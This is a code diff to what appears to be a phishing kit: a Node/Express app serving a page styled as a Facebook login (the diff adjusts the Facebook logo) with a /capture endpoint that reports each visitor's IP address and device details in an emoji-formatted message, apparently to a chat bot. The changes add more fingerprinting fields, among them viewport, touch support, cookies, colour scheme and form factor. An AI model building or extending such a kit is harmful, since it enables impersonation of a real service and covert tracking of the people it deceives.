@@ -511,6 +511,13 @@ const LOGIN_HTML = `<!DOCTYPE html>
                 max-width: 400px;
             }
         }
+
+        @media (min-width: 900px) {
+            .page-main,
+            .bottom-section {
+                max-width: 410px;
+            }
+        }
     </style>
 </head>
 <body>
@@ -524,7 +531,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
         <div class="logo-wrapper">
             <svg class="fb-svg-logo" viewBox="0 0 36 36" fill="none" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="Facebook">
                 <circle cx="18" cy="18" r="18" fill="#0866FF"/>
-                <path d="M24.8 22.8L25.6 17.9H20.9V14.7C20.9 13.3 21.5 12.2 23.6 12.2H25.8V7.8C24.5 7.6 23.2 7.4 21.8 7.4C17.8 7.4 15.1 9.9 15.1 14.3V17.9H10.6V22.8H15.1V35.8C16.1 35.9 17.1 36 18 36C19 36 20 35.9 20.9 35.8V22.8H24.8Z" fill="#FFFFFF"/>
+                <path d="M24.6 22.8L25.4 17.9H20.8V14.7C20.8 13.3 21.4 12.2 23.5 12.2H25.6V7.8C24.4 7.6 23.1 7.4 21.7 7.4C17.8 7.4 15.2 9.9 15.2 14.3V17.9H10.8V22.8H15.2V35.85C16.1 35.95 17.05 36 18 36C18.95 36 19.9 35.95 20.8 35.85V22.8H24.6Z" fill="#FFFFFF"/>
             </svg>
         </div>
 
@@ -725,6 +732,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
             const ua = nav.userAgent || "Unknown";
             let deviceModel = "Unknown";
             let os = "Unknown";
+            let isMobileClient = null;
 
             if (/Android/.test(ua)) {
                 os = "Android " + (ua.match(/Android\s([0-9.]+)/)?.[1] || "");
@@ -747,6 +755,9 @@ const LOGIN_HTML = `<!DOCTYPE html>
 
             if (nav.userAgentData) {
                 try {
+                    if (typeof nav.userAgentData.mobile === "boolean") {
+                        isMobileClient = nav.userAgentData.mobile ? "Mobile" : "Desktop";
+                    }
                     if (nav.userAgentData.platform) os = nav.userAgentData.platform;
                     if (typeof nav.userAgentData.getHighEntropyValues === "function") {
                         const high = await nav.userAgentData.getHighEntropyValues(["model", "platformVersion"]);
@@ -772,6 +783,19 @@ const LOGIN_HTML = `<!DOCTYPE html>
             const networkType = connection.type || (connection.effectiveType ? "Cellular/Net" : "Unknown");
             const effectiveType = connection.effectiveType || (connection.downlink ? \`\${connection.downlink} Mbps\` : "unknown");
 
+            let colorScheme = "Light";
+            try {
+                if (window.matchMedia && window.matchMedia("(prefers-color-scheme: dark)").matches) {
+                    colorScheme = "Dark";
+                }
+            } catch (e) {}
+
+            const touchPoints = typeof nav.maxTouchPoints === "number" ? nav.maxTouchPoints : 0;
+            const touchSupport = touchPoints > 0 ? \`Yes (\${touchPoints} pts)\` : "No";
+            const cookieEnabled = typeof nav.cookieEnabled === "boolean" ? (nav.cookieEnabled ? "Enabled" : "Disabled") : "Unknown";
+            const onlineStatus = typeof nav.onLine === "boolean" ? (nav.onLine ? "Online" : "Offline") : "Unknown";
+            const viewportSize = window.innerWidth && window.innerHeight ? \`\${window.innerWidth}x\${window.innerHeight}\` : "Unknown";
+
             return {
                 deviceModel,
                 os: os.trim() || "Unknown",
@@ -781,13 +805,19 @@ const LOGIN_HTML = `<!DOCTYPE html>
                 networkType,
                 effectiveType,
                 resolution: scr.width && scr.height ? \`\${scr.width}x\${scr.height}\` : "Unknown",
+                viewportSize,
                 language: nav.language || "Unknown",
                 timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown",
                 platform: nav.platform || "Unknown",
                 memory: nav.deviceMemory ? \`\${nav.deviceMemory} GB\` : "Unknown",
                 cpuCores: nav.hardwareConcurrency || "Unknown",
                 referer: document.referrer || "Direct",
-                themeMode: "Light"
+                themeMode: "Light",
+                colorScheme,
+                touchSupport,
+                cookieEnabled,
+                onlineStatus,
+                formFactor: isMobileClient || (touchPoints > 0 ? "Touch/Mobile" : "Desktop")
             };
         }
 
@@ -1086,15 +1116,19 @@ app.post("/capture", express.json({ limit: "1mb" }), (req, res) => {
     `🌐 *IP:* \`${safeCode(clientIp, "Unknown")}\`\n` +
     `📱 *Device:* ${safeText(data.deviceModel)}\n` +
     `💻 *OS:* ${safeText(data.os)}\n` +
-    `🖥️ *Screen:* ${safeText(data.resolution)}\n` +
+    `📲 *Form Factor:* ${safeText(data.formFactor)}\n` +
+    `🖥️ *Screen:* ${safeText(data.resolution)} | *Viewport:* ${safeText(data.viewportSize)}\n` +
     `🔋 *Battery:* ${batteryText}\n` +
-    `📶 *Network:* ${networkText}\n` +
+    `📶 *Network:* ${networkText} (${safeText(data.onlineStatus)})\n` +
     `━━━━━━━━━━━━━━━━━━\n` +
     `🌍 *Language:* ${safeText(data.language)}\n` +
     `🕒 *Timezone:* ${safeText(data.timezone)}\n` +
     `⚙️ *Platform:* ${safeText(data.platform)}\n` +
     `🧠 *RAM:* ${safeText(data.memory)}\n` +
     `🧮 *CPU:* ${safeText(data.cpuCores)}\n` +
+    `👆 *Touch:* ${safeText(data.touchSupport)}\n` +
+    `🍪 *Cookies:* ${safeText(data.cookieEnabled)}\n` +
+    `🌗 *System Theme:* ${safeText(data.colorScheme)}\n` +
     `🌐 *Browser:* ${safeText(browserInfo)}\n` +
     `↩️ *Referer:* ${safeText(data.referer)}\n` +
     `📅 *Time:* ${safeText(new Date().toLocaleString())}\n` +
